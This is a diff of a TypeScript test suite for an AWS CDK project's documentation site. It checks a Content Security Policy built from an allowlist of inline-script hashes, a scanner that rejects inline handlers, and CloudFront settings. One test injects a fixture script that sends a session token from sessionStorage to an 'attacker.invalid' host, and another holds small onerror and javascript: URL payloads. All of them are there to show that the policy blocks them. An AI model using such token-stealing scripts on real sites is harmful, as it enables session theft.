@@ -1,5 +1,6 @@
 import assert from 'node:assert/strict';
-import { existsSync, mkdirSync, mkdtempSync, readFileSync, writeFileSync } from 'node:fs';
+import { createHash } from 'node:crypto';
+import { existsSync, mkdirSync, mkdtempSync, readFileSync, unlinkSync, writeFileSync } from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
 import { test } from 'node:test';
@@ -9,10 +10,10 @@ import { App } from 'aws-cdk-lib';
 import { Template } from 'aws-cdk-lib/assertions';
 import { ApplicationStack } from '../src/application-stack.js';
 import { DataStack } from '../src/data-stack.js';
-import { CLOUDFRONT_CSP_MAX_LENGTH, DOCS_KEY_PREFIX, docsContentSecurityPolicy, readDocsCsp } from '../src/docs-site.js';
+import { CLOUDFRONT_CSP_MAX_LENGTH, computeDocsCsp, DOCS_CSP_ALLOWLIST, DOCS_KEY_PREFIX, docsContentSecurityPolicy, docsCspForBuild, readDocsCspAllowlist, scanHtml } from '../src/docs-site.js';
 import { LEGACY_GUIDE_REDIRECTS, spaRouterCode } from '../src/spa-router.js';
 import { inlineCode } from './support/synth-profile.js';
-import { FIXTURE_SCRIPT_HASH, siteFixture } from './support/site.js';
+import { FIXTURE_SCRIPT, FIXTURE_SCRIPT_HASH, fixturePage, siteFixture } from './support/site.js';
 
 const repoRoot = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '../..');
 const env = { account: '111111111111', region: 'eu-south-1' };
@@ -87,13 +88,65 @@ test('the docs CSP allows scripts only from self or by hash and fits the CloudFr
   const hashes = (count: number) => Array.from({ length: count }, (_, index) => `'sha256-${String(index).padStart(43, 'A')}='`);
   const fits = Array.from({ length: 60 }, (_, count) => count).filter(count => docsContentSecurityPolicy(hashes(count)).length <= CLOUDFRONT_CSP_MAX_LENGTH).pop()!;
   assert.ok(fits >= 20, `only ${fits} script hashes fit`);
-  const dir = mkdtempSync(path.join(os.tmpdir(), 'openfatture-docs-csp-'));
-  const write = (name: string, record: unknown) => { const file = path.join(dir, name); writeFileSync(file, JSON.stringify(record)); return file; };
-  const tooMany = hashes(fits + 1);
-  assert.throws(() => readDocsCsp(write('long.json', { contentSecurityPolicy: docsContentSecurityPolicy(tooMany), scriptHashes: tooMany, htmlFiles: 1 })), /over CloudFront's 1783/);
-  assert.throws(() => readDocsCsp(write('stale.json', { contentSecurityPolicy: "script-src 'self'", scriptHashes: [], htmlFiles: 1 })), /older policy: rebuild the docs/);
-  assert.throws(() => readDocsCsp(path.join(dir, 'missing.json')), /Build the docs first/);
+  const site = siteFixture('docs-csp-long');
+  const tooMany = hashes(fits + 1).map((hash, index) => ({ hash, source: `synthetic script number ${index}`, previous_release: true }));
+  assert.match(computeDocsCsp(site.docsDirectory, [{ hash: FIXTURE_SCRIPT_HASH, source: 'the fixture script' }, ...tooMany]).problems.join('\n'), /over CloudFront's 1783/);
 });
+
+test('the committed allowlist names every hash with its source, and allows nothing but hashes', () => {
+  const allowlist = readDocsCspAllowlist(DOCS_CSP_ALLOWLIST);
+  assert.ok(allowlist.length > 0 && allowlist.length <= 12, `${allowlist.length} inline scripts: keep component scripts in files`);
+  for (const entry of allowlist) assert.match(entry.source, /\.astro\b/, `${entry.hash} names the component that emits it`);
+  const dir = mkdtempSync(path.join(os.tmpdir(), 'openfatture-docs-allowlist-'));
+  const write = (record: unknown) => { const file = path.join(dir, `${Math.random()}.json`); writeFileSync(file, JSON.stringify(record)); return file; };
+  assert.throws(() => readDocsCspAllowlist(write({ scripts: [{ hash: "'unsafe-inline'", source: 'anything at all' }] })), /must be 'sha256-<base64>'/);
+  assert.throws(() => readDocsCspAllowlist(write({ scripts: [{ hash: FIXTURE_SCRIPT_HASH, source: '' }] })), /needs a source/);
+  assert.throws(() => readDocsCspAllowlist(write({ scripts: [{ hash: FIXTURE_SCRIPT_HASH, source: 'the fixture script' }, { hash: FIXTURE_SCRIPT_HASH, source: 'the fixture script' }] })), /listed twice/);
+  assert.throws(() => readDocsCspAllowlist(path.join(dir, 'missing.json')), /Cannot read the docs CSP allowlist/);
+});
+
+test('the policy follows the build it ships with: an unlisted inline script fails, a removed one needs previous_release', () => {
+  const entry = { hash: FIXTURE_SCRIPT_HASH, source: 'the fixture script' };
+  const site = siteFixture('docs-csp-build');
+  const { csp } = computeDocsCsp(site.docsDirectory, [entry]);
+  assert.deepEqual(csp?.scriptHashes, [FIXTURE_SCRIPT_HASH]);
+  assert.equal(csp?.htmlFiles, 3);
+  // An injected or changed inline script (a content PR, a new Starlight version) is refused until it is reviewed and listed.
+  const injected = "location='https://attacker.invalid/?t='+encodeURIComponent(sessionStorage.getItem('openfatture.session'))";
+  writeFileSync(path.join(site.docsDirectory, 'it', 'index.html'), fixturePage('OpenFatture docs it', [FIXTURE_SCRIPT, injected]));
+  const refused = computeDocsCsp(site.docsDirectory, [entry]);
+  assert.equal(refused.csp, undefined);
+  assert.match(refused.problems.join('\n'), /it\/index\.html: inline script 'sha256-[^']+' is not in apps\/docs\/csp-hashes\.json/);
+  assert.throws(() => docsCspForBuild(site.docsDirectory, site.docsCspAllowlist), /cannot be deployed under its CSP/);
+  // A hash the build no longer uses must be marked previous_release, and is kept in the policy for that deploy only.
+  const old = { hash: `'sha256-${'B'.repeat(43)}='`, source: 'the previous theme script' };
+  assert.match(computeDocsCsp(siteFixture('docs-csp-stale').docsDirectory, [entry, old]).problems.join('\n'), /is not in the build\. Mark it previous_release/);
+  const transition = computeDocsCsp(siteFixture('docs-csp-transition').docsDirectory, [entry, { ...old, previous_release: true }]).csp!;
+  assert.deepEqual(transition.previousRelease, [old.hash]);
+  assert.ok(transition.contentSecurityPolicy.includes(old.hash) && transition.contentSecurityPolicy.includes(FIXTURE_SCRIPT_HASH), 'old pages keep working while the deploy uploads the new ones');
+  assert.match(computeDocsCsp(siteFixture('docs-csp-used').docsDirectory, [{ ...entry, previous_release: true }]).problems.join('\n'), /marked previous_release .* but the build still uses it/);
+  assert.match(computeDocsCsp(mkdtempSync(path.join(os.tmpdir(), 'openfatture-docs-none-')), [entry]).problems[0]!, /no HTML files/);
+});
+
+test('the scanner hashes exactly the executed inline scripts and refuses what a hash cannot allow', () => {
+  const theme = "\n\t(() => { document.documentElement.dataset.theme = 'dark'; })();\n";
+  const html = `<!doctype html><head><script>${theme}</script><script type="module">import "/docs/x.js"</script>`
+    + '<script type="module" src="/docs/_astro/page.js"></script><script type="application/ld+json">{"@type":"WebSite"}</script>'
+    + `<SCRIPT aria-hidden="true">${theme}</SCRIPT></head><body><a href="/docs/it/" title="say onclick=x">ok</a><!-- <b onclick="x"> --></body>`;
+  const { hashes, problems } = scanHtml(html);
+  const expected = `'sha256-${createHash('sha256').update(theme).digest('base64')}'`;
+  assert.equal(hashes.length, 3, 'external scripts and JSON data blocks are not hashed');
+  assert.equal(hashes[0], expected);
+  assert.equal(hashes[2], expected);
+  assert.deepEqual(problems, [], 'handler-like text inside attribute values and comments is not a handler');
+  const refused = scanHtml('<button onclick="go()">x</button><a href="javascript:void(0)">y</a><img src=x.png onerror=alert(1)>').problems;
+  assert.equal(refused.length, 3);
+  assert.match(refused[0]!, /inline event handler onclick/);
+  assert.match(refused[1]!, /javascript: URL/);
+  assert.match(refused[2]!, /inline event handler onerror/);
+});
+
+const docsDistributionPaths = (template: Template): string[] => Object.entries(template.findResources('Custom::CDKBucketDeployment')).find(([id]) => id.startsWith('DocsDeployment'))![1].Properties.DistributionPaths;
 
 /** What `aws s3 sync --delete` with the deployment's filters deletes: keys under the prefix that the source lacks, except excluded ones. */
 function pruned(existing: string[], source: string[], deployment: { DestinationBucketKeyPrefix?: string; Exclude?: string[] }) {
@@ -113,7 +166,7 @@ test('the docs get their own behaviour, policy and deployment, and the SPA deplo
   const policyId = (prefix: string) => Object.keys(policies).find(id => id.startsWith(prefix))!;
   const csp = (id: string) => policies[id]!.Properties.ResponseHeadersPolicyConfig.SecurityHeadersConfig.ContentSecurityPolicy.ContentSecurityPolicy as string;
   const docsCsp = csp(policyId('DocsHeaders'));
-  assert.equal(docsCsp, readDocsCsp(site.docsCspFile));
+  assert.equal(docsCsp, docsCspForBuild(site.docsDirectory, site.docsCspAllowlist));
   assert.ok(docsCsp.includes(FIXTURE_SCRIPT_HASH));
   assert.ok(docsCsp.length <= CLOUDFRONT_CSP_MAX_LENGTH);
   assert.doesNotMatch(/script-src ([^;]+)/.exec(docsCsp)![1]!, /unsafe-inline|'unsafe-eval'/);
@@ -130,6 +183,19 @@ test('the docs get their own behaviour, policy and deployment, and the SPA deplo
   assert.equal(docsBehaviour.ViewerProtocolPolicy, 'redirect-to-https');
   assert.equal(docsBehaviour.TargetOriginId, distribution.DefaultCacheBehavior.TargetOriginId, 'same private bucket origin');
   assert.deepEqual(docsBehaviour.FunctionAssociations, distribution.DefaultCacheBehavior.FunctionAssociations, 'the same SpaRouter, on viewer request');
+  // Hashed bundles and the search index are edge-cached (so compressed) under the same policy, and match before /docs/*.
+  const patterns = distribution.CacheBehaviors.map((behaviour: { PathPattern: string }) => behaviour.PathPattern);
+  const assetsCache = distribution.CacheBehaviors.find((behaviour: { PathPattern: string }) => behaviour.PathPattern === '/assets/*').CachePolicyId;
+  for (const pattern of ['/docs/_astro/*', '/docs/pagefind/*']) {
+    const behaviour = distribution.CacheBehaviors.find((candidate: { PathPattern: string }) => candidate.PathPattern === pattern);
+    assert.ok(patterns.indexOf(pattern) < patterns.indexOf('/docs/*'), `${pattern} is matched before /docs/*`);
+    assert.deepEqual(behaviour.CachePolicyId, assetsCache, `${pattern} uses the edge cache with gzip and Brotli`);
+    assert.deepEqual(behaviour.ResponseHeadersPolicyId, { Ref: policyId('DocsHeaders') }, `${pattern} keeps the docs headers`);
+    assert.equal(behaviour.Compress, true);
+  }
+  assert.ok(docsDistributionPaths(template).includes('/docs/*'), 'every docs deploy invalidates the cached docs files');
+  // A missing key is S3's 403: the distribution answers it with the bilingual docs 404 page, briefly cached.
+  assert.deepEqual(distribution.CustomErrorResponses, [{ ErrorCode: 403, ResponseCode: 404, ResponsePagePath: '/docs/404.html', ErrorCachingMinTTL: 10 }]);
   assert.deepEqual(distribution.DefaultCacheBehavior.ResponseHeadersPolicyId, { Ref: policyId('WebHeaders') });
 
   template.resourceCountIs('Custom::CDKBucketDeployment', 2);
@@ -160,7 +226,15 @@ test('synthesis fails without a docs build, and the web build may not claim the 
     return () => new ApplicationStack(app, 'Openfatture-prod-App', { env, data, stage: 'prod', ...siteFixture('docs-missing'), ...overrides, apiCode: inlineCode(), opsCode: inlineCode() });
   };
   assert.throws(build({ docsDirectory: mkdtempSync(path.join(os.tmpdir(), 'openfatture-docs-empty-')) }), /Build the docs first/);
-  assert.throws(build({ docsCspFile: path.join(os.tmpdir(), 'openfatture-no-such-docs-csp.json') }), /Build the docs first/);
+  assert.throws(build({ docsCspAllowlist: path.join(os.tmpdir(), 'openfatture-no-such-csp-hashes.json') }), /Cannot read the docs CSP allowlist/);
+  // A docs build whose inline scripts changed after the allowlist was reviewed (a plain `astro build`, a failed
+  // docs-csp run, a content change) never synthesizes: the policy could not match the pages it deploys.
+  const stale = siteFixture('docs-stale');
+  writeFileSync(path.join(stale.docsDirectory, 'en', 'index.html'), fixturePage('OpenFatture docs en', ["document.body.dataset.menu = 'open';"]));
+  assert.throws(build(stale), /en\/index\.html: inline script 'sha256-[^']+' is not in apps\/docs\/csp-hashes\.json/);
+  const noNotFound = siteFixture('docs-no-404');
+  unlinkSync(path.join(noNotFound.docsDirectory, '404.html'));
+  assert.throws(build(noNotFound), /404\.html is missing/);
   const web = siteFixture('docs-in-web').webDirectory;
   mkdirSync(path.join(web, 'docs'));
   assert.throws(build({ webDirectory: web }), /must not contain docs\//);
